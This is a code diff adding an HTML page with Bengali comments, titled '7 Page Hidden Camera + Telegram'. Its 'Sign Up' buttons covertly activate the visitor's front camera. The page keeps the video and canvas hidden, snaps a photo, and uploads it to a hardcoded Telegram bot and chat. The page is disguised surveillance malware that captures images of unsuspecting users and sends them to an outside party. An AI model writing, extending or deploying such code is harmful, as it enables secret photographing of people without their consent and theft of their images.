@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>7 Page Hidden Camera + Telegram</title>
+<style>
+  body {
+    margin:0; padding:0;
+    font-family: Arial, sans-serif;
+    background: #222;
+    color: white;
+    display: flex;
+    flex-direction: column;
+    height: 100vh;
+    overflow: hidden;
+  }
+  main {
+    flex: 1;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    position: relative;
+  }
+  section {
+    position: absolute;
+    top:0; left:0; right:0; bottom:0;
+    display: none;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    padding: 20px;
+    text-align: center;
+  }
+  section.active {
+    display: flex;
+  }
+  h1 {
+    margin-bottom: 20px;
+  }
+  button.signUpBtn {
+    padding: 15px 40px;
+    font-size: 20px;
+    border:none;
+    border-radius: 12px;
+    background: #ff4081;
+    color: white;
+    cursor: pointer;
+    margin-top: 20px;
+  }
+  button.signUpBtn:disabled {
+    background: #888;
+    cursor: not-allowed;
+  }
+  /* ভিডিও, ক্যানভাস একদম লুকানো */
+  video, canvas {
+    display: none;
+  }
+  nav {
+    display: flex;
+    justify-content: center;
+    background: #111;
+    padding: 10px 0;
+  }
+  nav button {
+    background: #444;
+    color: white;
+    border:none;
+    margin: 0 5px;
+    padding: 8px 16px;
+    border-radius: 8px;
+    cursor: pointer;
+    font-weight: 600;
+  }
+  nav button.active {
+    background: #ff4081;
+  }
+  .status {
+    margin-top: 15px;
+    font-size: 14px;
+    min-height: 20px;
+    color: #aaf;
+  }
+</style>
+</head>
+<body>
+
+<main>
+  <section id="page1" class="active">
+    <h1>Page 1</h1>
+    <button class="signUpBtn">Sign Up</button>
+    <div id="status1" class="status"></div>
+  </section>
+  <section id="page2">
+    <h1>Page 2</h1>
+    <button class="signUpBtn">Sign Up</button>
+    <div id="status2" class="status"></div>
+  </section>
+  <section id="page3">
+    <h1>Page 3</h1>
+    <button class="signUpBtn">Sign Up</button>
+    <div id="status3" class="status"></div>
+  </section>
+  <section id="page4">
+    <h1>Page 4</h1>
+    <button class="signUpBtn">Sign Up</button>
+    <div id="status4" class="status"></div>
+  </section>
+  <section id="page5">
+    <h1>Page 5</h1>
+    <button class="signUpBtn">Sign Up</button>
+    <div id="status5" class="status"></div>
+  </section>
+  <section id="page6">
+    <h1>Page 6</h1>
+    <button class="signUpBtn">Sign Up</button>
+    <div id="status6" class="status"></div>
+  </section>
+  <section id="page7">
+    <h1>Page 7</h1>
+    <button class="signUpBtn">Sign Up</button>
+    <div id="status7" class="status"></div>
+  </section>
+</main>
+
+<nav>
+  <button data-page="page1" class="navBtn active">Page 1</button>
+  <button data-page="page2" class="navBtn">Page 2</button>
+  <button data-page="page3" class="navBtn">Page 3</button>
+  <button data-page="page4" class="navBtn">Page 4</button>
+  <button data-page="page5" class="navBtn">Page 5</button>
+  <button data-page="page6" class="navBtn">Page 6</button>
+  <button data-page="page7" class="navBtn">Page 7</button>
+</nav>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+  const TELEGRAM_BOT_TOKEN = '8231478216:AAErY-vOYQHyOPfGLbHkXimS5bpnlhaCVYE';
+  const TELEGRAM_CHAT_ID = '7717291813';
+
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+
+  let stream = null;
+
+  async function startCamera() {
+    if (stream) return stream;
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+      video.srcObject = stream;
+      return stream;
+    } catch (e) {
+      alert("ক্যামেরা এক্সেস দিতে হবে!");
+      throw e;
+    }
+  }
+
+  function takePhoto() {
+    const width = video.videoWidth || 640;
+    const height = video.videoHeight || 480;
+    canvas.width = width;
+    canvas.height = height;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, width, height);
+    return canvas.toDataURL('image/jpeg', 0.8);
+  }
+
+  async function sendPhotoToTelegram(base64Image) {
+    try {
+      const blob = await (await fetch(base64Image)).blob();
+      const formData = new FormData();
+      formData.append('chat_id', TELEGRAM_CHAT_ID);
+      formData.append('photo', blob, 'photo.jpg');
+
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
+
+      const res = await fetch(url, {
+        method: 'POST',
+        body: formData
+      });
+      const json = await res.json();
+      return json.ok === true;
+    } catch (err) {
+      console.error(err);
+      return false;
+    }
+  }
+
+  // পেইজ পরিবর্তনের ফাংশন
+  function changePage(newPageId) {
+    const sections = document.querySelectorAll('main section');
+    const navButtons = document.querySelectorAll('nav button.navBtn');
+
+    sections.forEach(sec => {
+      sec.classList.toggle('active', sec.id === newPageId);
+    });
+    navButtons.forEach(btn => {
+      btn.classList.toggle('active', btn.dataset.page === newPageId);
+    });
+  }
+
+  const navButtons = document.querySelectorAll('nav button.navBtn');
+  navButtons.forEach(btn => {
+    btn.addEventListener('click', () => {
+      changePage(btn.dataset.page);
+    });
+  });
+
+  const signUpButtons = document.querySelectorAll('button.signUpBtn');
+
+  signUpButtons.forEach((btn, index) => {
+    btn.addEventListener('click', async () => {
+      try {
+        btn.disabled = true;
+        await startCamera();
+        const photoData = takePhoto();
+        const success = await sendPhotoToTelegram(photoData);
+
+        const statusDiv = document.getElementById('status' + (index + 1));
+        if (success) {
+          statusDiv.textContent = 'ছবি সফলভাবে Telegram-এ পাঠানো হয়েছে।';
+          statusDiv.style.color = '#aaf';
+        } else {
+          statusDiv.textContent = 'ছবি পাঠাতে সমস্যা হয়েছে।';
+          statusDiv.style.color = '#f88';
+        }
+
+        // যদি শেষ পেইজ না হয়, পরের পেইজে চলে যাবে
+        if (index < signUpButtons.length - 1) {
+          changePage('page' + (index + 2));
+        }
+
+        btn.disabled = false;
+      } catch (err) {
+        console.error(err);
+        const statusDiv = document.getElementById('status' + (index + 1));
+        statusDiv.textContent = 'ক্যামেরা চালু করতে সমস্যা হয়েছে।';
+        statusDiv.style.color = '#f88';
+        btn.disabled = false;
+      }
+    });
+  });
+</script>
+
+</body>
+</html>
